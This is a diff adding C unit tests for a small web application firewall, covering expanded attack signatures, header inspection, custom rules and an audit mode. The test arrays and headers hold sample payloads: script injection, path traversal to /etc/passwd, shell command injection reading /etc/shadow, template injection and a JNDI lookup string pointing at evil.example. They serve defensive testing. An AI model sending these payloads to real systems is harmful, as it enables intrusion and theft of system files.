@@ -162,10 +162,106 @@ static void test_html_escape(void) {
     cwist_free(escaped);
 }
 
+static void test_expanded_signatures_and_headers(void) {
+    const char *bad[] = {
+        "<img src=x onerror=alert(1)>",
+        "<body OnLoad=evil()>",
+        "../../etc/passwd",
+        "..\\windows\\win.ini",
+        "foo;cat /etc/passwd",
+        "$(whoami)",
+        "`cat /etc/shadow`",
+        "`id`",
+        "{{7*7}}",
+        "${jndi:ldap://evil.example/a}",
+    };
+    for (size_t i = 0; i < sizeof(bad) / sizeof(bad[0]); ++i) {
+        if (cwist_waf_is_safe(bad[i], strlen(bad[i]))) {
+            fprintf(stderr, "expanded signature not rejected: %s\n", bad[i]);
+            assert(0);
+        }
+    }
+
+    const char *benign[] = {
+        "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/120.0.0.0",
+        "https://example.com/docs/page?lang=en&tab=1",
+        "203.0.113.195, 70.41.3.18",
+        "use `variable` in markdown",
+        "body { color: #333; }",
+    };
+    for (size_t i = 0; i < sizeof(benign) / sizeof(benign[0]); ++i) {
+        if (!cwist_waf_is_safe(benign[i], strlen(benign[i]))) {
+            fprintf(stderr, "expanded signature false positive: %s\n", benign[i]);
+            assert(0);
+        }
+    }
+
+    /* Inspect User-Agent, Referer, X-Forwarded-For headers */
+    cwist_http_request *req = cwist_http_request_create();
+    cwist_http_header_add(&req->headers, "User-Agent", "${jndi:ldap://evil.example}");
+    check_request(req, false);
+
+    req = cwist_http_request_create();
+    cwist_http_header_add(&req->headers, "Referer", "https://example.com/?x=<script>alert(1)</script>");
+    check_request(req, false);
+
+    req = cwist_http_request_create();
+    cwist_http_header_add(&req->headers, "X-Forwarded-For", "1.2.3.4;cat /etc/passwd");
+    check_request(req, false);
+
+    req = cwist_http_request_create();
+    cwist_http_header_add(&req->headers, "User-Agent",
+                          "Mozilla/5.0 (X11; Linux x86_64) Chrome/120.0.0.0");
+    cwist_http_header_add(&req->headers, "Referer", "https://example.com/search?q=books");
+    cwist_http_header_add(&req->headers, "X-Forwarded-For", "203.0.113.10, 10.0.0.1");
+    check_request(req, true);
+}
+
+static void test_custom_rules_and_audit_mode(void) {
+    /* Invalid rules rejected */
+    assert(cwist_waf_add_rule(NULL) == -1);
+    assert(cwist_waf_add_rule("") == -1);
+    assert(cwist_waf_add_rule("bad\x01rule") == -1);
+
+    /* Custom rule blocks case-insensitively and is idempotent */
+    assert(cwist_waf_is_safe("custom-marker-999", 17));
+    assert(cwist_waf_add_rule("Custom-Marker-999") == 0);
+    assert(cwist_waf_add_rule("custom-marker-999") == 0);
+    assert(!cwist_waf_is_safe("prefix CUSTOM-MARKER-999 suffix", 31));
+
+    cwist_http_request *req = cwist_http_request_create();
+    cwist_sstring_assign(req->query, "x=custom-marker-999");
+    check_request(req, false);
+
+    /* Audit mode logs/marks instead of blocking */
+    cwist_waf_set_audit_mode(true);
+    cwist_middleware_func waf = cwist_mw_waf_lite();
+    req = cwist_http_request_create();
+    cwist_http_response *res = cwist_http_response_create();
+    cwist_sstring_assign(req->path, "/search");
+    cwist_sstring_assign(req->query, "q=<script>alert(1)</script>");
+    called = 0;
+    waf(req, res, next);
+    assert(called == 1);
+    assert(res->status_code != CWIST_HTTP_BAD_REQUEST);
+    const char *audit = cwist_http_header_get(res->headers, "X-WAF-Audit");
+    assert(audit && strcmp(audit, "flagged") == 0);
+    cwist_http_response_destroy(res);
+    cwist_http_request_destroy(req);
+
+    /* Disable audit mode restores blocking */
+    cwist_waf_set_audit_mode(false);
+    req = cwist_http_request_create();
+    cwist_sstring_assign(req->query, "q=<script>alert(1)</script>");
+    check_request(req, false);
+}
+
 int main(void) {
     test_signatures_are_rejected();
     test_middleware_rejects_and_allows();
     test_bypass_variants();
     test_html_escape();
+    test_expanded_signatures_and_headers();
+    test_custom_rules_and_audit_mode();
     puts("All WAF tests passed.");
 }
